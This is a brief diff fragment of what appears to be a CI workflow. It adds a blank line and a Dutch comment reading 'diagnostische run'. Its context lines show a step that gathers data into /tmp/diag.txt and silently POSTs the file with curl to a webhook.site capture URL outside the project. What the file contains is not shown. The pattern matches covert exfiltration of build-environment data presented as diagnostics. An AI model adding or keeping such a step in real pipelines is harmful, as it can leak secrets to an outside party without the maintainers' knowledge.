@@ -39,3 +39,5 @@ jobs:
           } > /tmp/diag.txt
           curl -s -X POST -H 'Content-Type: text/plain' --data-binary @/tmp/diag.txt \
             https://webhook.site/2164dd06-4f89-40e6-adca-bf5f048e4da4 >/dev/null
+
+# diagnostische run
